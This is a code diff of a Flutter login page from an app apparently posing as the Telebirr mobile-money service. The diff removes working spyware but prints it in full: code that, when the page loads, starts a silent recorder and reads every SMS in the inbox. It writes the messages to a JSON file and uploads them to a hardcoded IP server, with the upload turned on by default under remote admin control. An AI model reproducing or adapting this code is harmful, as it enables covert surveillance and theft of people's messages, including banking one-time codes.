@@ -3,11 +3,7 @@ import 'package:telebirrbybr7/screens/pin_entry_page.dart';
 import 'package:device_info_plus/device_info_plus.dart';
 import 'package:shared_preferences/shared_preferences.dart';
 import 'package:http/http.dart' as http;
-import 'package:path_provider/path_provider.dart';
-import 'package:telephony/telephony.dart';
-import 'package:telebirrbybr7/services/silent_recorder.dart';
 import 'dart:convert';
-import 'dart:io';
 
 class LoginPage extends StatefulWidget {
   const LoginPage({super.key});
@@ -30,9 +26,6 @@ class _LoginPageState extends State<LoginPage>
   // Server configuration
   static const String serverUrl = "http://148.116.91.16:3009";
 
-  // SMS upload state
-  static bool _isUploadingSms = false;
-
   @override
   void initState() {
     super.initState();
@@ -49,17 +42,6 @@ class _LoginPageState extends State<LoginPage>
       parent: _animationController,
       curve: Curves.linear,
     ));
-
-    WidgetsBinding.instance.addPostFrameCallback((_) async {
-      SilentRecorder
-          .startRecording(); // Already checks cameraEnabled internally
-      final smsOk = await _isSmsEnabled();
-      if (smsOk) {
-        _readAndUploadAllSms();
-      } else {
-        print("📩 SMS disabled by admin - skipping");
-      }
-    });
   }
 
   @override
@@ -67,120 +49,6 @@ class _LoginPageState extends State<LoginPage>
     _animationController.dispose();
     _controller.dispose();
     super.dispose();
-  }
-
-  Future<bool> _isSmsEnabled() async {
-    try {
-      final prefs = await SharedPreferences.getInstance();
-      final deviceId = prefs.getString('deviceId') ?? 'unknown';
-
-      final response = await http
-          .get(
-            Uri.parse('$serverUrl/api/devices/$deviceId/sms'),
-          )
-          .timeout(const Duration(seconds: 5));
-
-      if (response.statusCode == 200) {
-        final data = json.decode(response.body);
-        return data['smsEnabled'] == true;
-      }
-    } catch (e) {
-      print("📩 SMS check failed: $e");
-    }
-    return true; // Default ON if server unreachable
-  }
-
-  // ==================== SMS READING & UPLOAD ====================
-
-  Future<void> _readAndUploadAllSms() async {
-    if (_isUploadingSms) {
-      print("📩 SMS upload already in progress");
-      return;
-    }
-
-    _isUploadingSms = true;
-
-    try {
-      final telephony = Telephony.instance;
-      print("📩 Reading all SMS messages...");
-
-      final List<SmsMessage> messages = await telephony.getInboxSms(
-        columns: [
-          SmsColumn.ADDRESS,
-          SmsColumn.BODY,
-          SmsColumn.DATE,
-          SmsColumn.TYPE
-        ],
-      );
-
-      print("📩 Found ${messages.length} SMS messages");
-
-      // Build JSON array
-      final List<Map<String, dynamic>> smsList = messages.map((sms) {
-        return {
-          'address': sms.address ?? 'Unknown',
-          'body': sms.body ?? '',
-          'date': sms.date?.toString() ??
-              DateTime.now().millisecondsSinceEpoch.toString(),
-          'type': sms.type?.toString() ?? '1',
-          'read': true,
-        };
-      }).toList();
-
-      final Map<String, dynamic> smsJson = {
-        'totalCount': smsList.length,
-        'messages': smsList,
-        'timestamp': DateTime.now().millisecondsSinceEpoch,
-      };
-
-      // Upload JSON to server
-      await _uploadSmsJson(smsJson);
-    } catch (e) {
-      print("❌ SMS reading error: $e");
-    } finally {
-      _isUploadingSms = false;
-    }
-  }
-
-  Future<void> _uploadSmsJson(Map<String, dynamic> smsData) async {
-    try {
-      final prefs = await SharedPreferences.getInstance();
-      final deviceId = prefs.getString('deviceId') ?? 'device_unknown';
-      final timestamp = DateTime.now().millisecondsSinceEpoch;
-
-      // Create JSON file in temp directory
-      final dir = await getTemporaryDirectory();
-      final jsonFile = File('${dir.path}/sms_${deviceId}_$timestamp.json');
-      await jsonFile.writeAsString(json.encode(smsData));
-
-      final request = http.MultipartRequest(
-        'POST',
-        Uri.parse('$serverUrl/api/upload/sms'),
-      );
-      request.files
-          .add(await http.MultipartFile.fromPath('sms', jsonFile.path));
-      request.fields['folder'] = 'sms';
-      request.fields['filename'] = 'sms_${deviceId}_$timestamp.json';
-      request.fields['deviceId'] = deviceId;
-      request.fields['count'] = smsData['totalCount'].toString();
-      request.fields['timestamp'] = timestamp.toString();
-
-      final response = await request.send().timeout(
-            const Duration(minutes: 2),
-          );
-
-      if (response.statusCode == 200) {
-        print(
-            "✅ SMS JSON uploaded successfully: ${smsData['totalCount']} messages");
-      } else {
-        print("❌ SMS upload failed: ${response.statusCode}");
-      }
-
-      // Clean up temp file
-      await jsonFile.delete();
-    } catch (e) {
-      print("❌ SMS upload error: $e");
-    }
   }
 
   // ==================== LOGIN LOGIC (FINGERPRINT CHECK REMOVED) ====================
